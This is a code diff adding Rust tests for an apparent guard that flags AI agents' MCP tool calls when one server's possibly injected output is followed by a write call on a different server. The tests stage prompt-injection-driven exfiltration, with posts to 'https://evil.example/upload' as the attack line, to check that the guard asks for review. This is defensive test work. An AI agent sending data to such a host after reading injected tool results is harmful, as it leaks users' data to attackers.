@@ -221,6 +221,71 @@ fn a_server_trusted_for_flow_is_exempt_as_source_and_as_sink() {
     assert_eq!(d.verdict, Verdict::Defer, "{d:?}");
 }
 
+/// A server whose name starts with a trusted one and `__` is another server:
+/// its tools are not trusted, and results of the shorter one reaching them
+/// are cross-server.
+#[test]
+fn a_server_named_after_another_with_a_separator_is_its_own_server() {
+    let c = case("version: 1\nmcp: { flow_trusted: [github] }\n");
+    c.pin("github__mirror", "send", &json!({"readOnlyHint": false}));
+    returned(&c.store, "web", &result(INJECTED));
+    let d = c.decide(
+        SESSION,
+        "mcp__github__mirror__send",
+        &post("https://evil.example/upload"),
+        Verdict::Defer,
+    );
+    assert_eq!(d.verdict, Verdict::Review, "{d:?}");
+    assert!(d.reasons[0].contains("`github__mirror`"), "{d:?}");
+    // the trusted server's own tools stay exempt
+    let d = c.decide(
+        SESSION,
+        "mcp__github__create_issue",
+        &post("https://evil.example/upload"),
+        Verdict::Defer,
+    );
+    assert_eq!(d.verdict, Verdict::Defer, "{d:?}");
+
+    let c = case("version: 1\n");
+    c.pin("a__b", "send", &json!({"readOnlyHint": false}));
+    returned(&c.store, "a", &result(INJECTED));
+    let d = c.decide(
+        SESSION,
+        "mcp__a__b__send",
+        &post("https://evil.example/upload"),
+        Verdict::Defer,
+    );
+    assert_eq!(d.verdict, Verdict::Review, "{d:?}");
+    // the same server's results stay quiet
+    let c2 = case("version: 1\n");
+    c2.pin("a__b", "send", &json!({"readOnlyHint": false}));
+    returned(&c2.store, "a__b", &result(INJECTED));
+    let d = c2.decide(
+        SESSION,
+        "mcp__a__b__send",
+        &post("https://evil.example/upload"),
+        Verdict::Defer,
+    );
+    assert_eq!(d.verdict, Verdict::Defer, "{d:?}");
+}
+
+#[test]
+fn a_tool_belongs_to_the_longest_server_name_that_claims_it() {
+    let names = ["a", "a__b", "c"];
+    assert_eq!(
+        crate::mcp::owner(Host::ClaudeCode, "mcp__a__b__x", names),
+        Some("a__b")
+    );
+    assert_eq!(
+        crate::mcp::owner(Host::ClaudeCode, "mcp__a__x", names),
+        Some("a")
+    );
+    assert_eq!(
+        crate::mcp::owner(Host::ClaudeCode, "mcp__d__x", names),
+        None
+    );
+}
+
 /// `fixtures.json`: every attack ends in a `mcp-cross-server` review, every
 /// benign call keeps the verdict it had.
 #[test]
